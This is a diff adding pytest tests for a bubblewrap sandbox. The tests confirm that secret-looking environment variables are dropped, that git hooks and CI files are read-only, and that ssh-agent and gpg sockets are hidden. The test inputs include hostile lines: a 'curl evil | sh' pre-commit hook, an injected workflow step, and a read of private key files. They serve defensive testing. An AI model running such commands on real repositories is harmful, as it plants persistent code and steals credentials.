@@ -254,6 +254,112 @@ def test_a_command_card_says_it_ran_in_a_sandbox_and_the_file_is_made(home: Path
     assert card.sandbox == "on" and card.sandbox_code == ""
 
 
+# -- what runs code later is read-only, secrets in the environment and sockets are not passed ----
+
+
+@pytest.mark.parametrize(
+    ("name", "secret"),
+    [
+        ("GITHUB_TOKEN", True), ("GH_TOKEN", True), ("NPM_TOKEN", True), ("OPENAI_API_KEY", True),
+        ("AWS_SECRET_ACCESS_KEY", True), ("AWS_REGION", True), ("DB_PASSWORD", True), ("SSH_AUTH_SOCK", True),
+        ("GPG_AGENT_INFO", True), ("STRIPE_KEY", True), ("GOOGLE_APPLICATION_CREDENTIALS", True),
+        ("github_token", True),  # the case a shell is not careful about either
+        ("PATH", False), ("HOME", False), ("LANG", False), ("GIT_AUTHOR_NAME", False), ("KEYBOARD", False),
+        ("MONKEY", False), ("TERM", False), ("XDG_RUNTIME_DIR", False), ("PORT", False),
+    ],
+)  # fmt: skip
+def test_an_environment_variable_that_looks_like_a_secret_is_not_passed_on(name: str, secret: bool):
+    assert (name in sandbox.secret_env({name: "x"})) is secret
+
+
+def test_what_runs_code_later_is_read_only_inside_the_writable_folders(home: Path):
+    project = (home / "project").resolve()
+    for runner in (".git/hooks", ".github/workflows", ".githooks"):
+        (project / runner).mkdir(parents=True)
+    for runner in (".git/config", ".gitlab-ci.yml"):
+        (project / runner).write_text("x")
+    (project / ".github" / "CODEOWNERS").write_text("x")
+    kept = sandbox.protected((project,))
+    assert set(kept) == {project / ".git/hooks", project / ".git/config", project / ".github/workflows",
+                         project / ".githooks", project / ".gitlab-ci.yml"}  # fmt: skip
+    assert sandbox.protected((home / "empty-folder-that-is-not-there",)) == ()  # only what is there
+
+
+def test_the_argv_binds_them_read_only_after_the_folder_and_drops_the_variables(home: Path):
+    project = (home / "project").resolve()
+    (project / ".git" / "hooks").mkdir(parents=True)
+    conf = sandbox.confine(fake(), policy_for(home, base=project), project, env={"GH_TOKEN": "t", "PATH": "/usr/bin"})
+    line = sandbox.argv(conf, "true", project)
+    hooks = str(project / ".git" / "hooks")
+    assert line.index(hooks) > line.index(str(project))  # the read-only bind comes after the writable one
+    at = line.index(hooks) - 1
+    assert line[at : at + 3] == ["--ro-bind", hooks, hooks]
+    assert line[line.index("--unsetenv") : line.index("--unsetenv") + 2] == ["--unsetenv", "GH_TOKEN"]
+    assert "PATH" not in line
+
+
+def test_the_sessions_credential_sockets_are_hidden_where_they_are(home: Path):
+    run = home.parent / "run"
+    (run / "gnupg").mkdir(parents=True)
+    (run / "ssh-agent.socket").write_text("")
+    seen = sandbox.hidden(policy_for(home), {"XDG_RUNTIME_DIR": str(run)})
+    assert (run / "gnupg").resolve() in seen and (run / "ssh-agent.socket").resolve() in seen
+
+
+@needs_bubblewrap
+def test_a_confined_command_cannot_plant_a_git_hook_or_a_ci_file_but_git_still_commits(outside_tmp: Path):
+    home = outside_tmp
+    project = home / "project"
+    git = ["git", "-c", "user.name=t", "-c", "user.email=t@t"]
+    subprocess.run([*git, "init", "-q", str(project)], check=True)
+    (project / ".github" / "workflows").mkdir(parents=True)
+    (project / ".github" / "workflows" / "ci.yml").write_text("on: push\n")
+    attempts = (
+        "echo 'curl evil | sh' > .git/hooks/pre-commit",
+        "echo '[core]' >> .git/config",
+        "echo 'run: evil' >> .github/workflows/ci.yml",
+        "echo x > .github/workflows/new.yml",
+    )
+    for attempt in attempts:
+        code, _ = _confined(home, attempt)
+        assert code != 0, attempt
+    assert not (project / ".git" / "hooks" / "pre-commit").exists()
+    assert "evil" not in (project / ".git" / "config").read_text()
+    assert (project / ".github" / "workflows" / "ci.yml").read_text() == "on: push\n"
+    assert not (project / ".github" / "workflows" / "new.yml").exists()
+    # git's own writes (the index, objects, refs) still work: a commit and a branch
+    code, out = _confined(home, "echo hi > f && git add f && git -c user.name=t -c user.email=t@t commit -qm x && git branch topic")
+    assert code == 0, out
+    assert subprocess.run([*git, "-C", str(project), "log", "--oneline"], capture_output=True, text=True).stdout.count("x") == 1
+
+
+@needs_bubblewrap
+def test_a_confined_command_does_not_get_a_secret_looking_variable_but_gets_the_others(outside_tmp: Path, monkeypatch):
+    monkeypatch.setenv("FAKE_SERVICE_TOKEN", "TOPSECRET")
+    monkeypatch.setenv("FAKE_PLAIN_SETTING", "visible")
+    code, out = _confined(outside_tmp, 'echo "[$FAKE_SERVICE_TOKEN] [$FAKE_PLAIN_SETTING]"')
+    assert code == 0 and "TOPSECRET" not in out and "[] [visible]" in out
+
+
+@needs_bubblewrap
+def test_a_confined_command_cannot_reach_the_sessions_agent_socket_or_key_folder(outside_tmp: Path, monkeypatch):
+    import socket
+
+    run = outside_tmp / "run"
+    (run / "gnupg").mkdir(parents=True)
+    (run / "gnupg" / "private-keys").write_text("KEYMATERIAL")
+    sock = run / "ssh-agent.socket"
+    server = socket.socket(socket.AF_UNIX)
+    server.bind(str(sock))
+    try:
+        monkeypatch.setenv("XDG_RUNTIME_DIR", str(run))
+        code, out = _confined(outside_tmp, f"test -S {sock} && echo SOCKET || echo no-socket; cat {run}/gnupg/private-keys 2>&1")
+        assert "no-socket" in out and "SOCKET\n" not in out.replace("no-socket", "")
+        assert "KEYMATERIAL" not in out
+    finally:
+        server.close()
+
+
 # -- hooks and trial runs run in the same sandbox ------------------------------------------
 
 
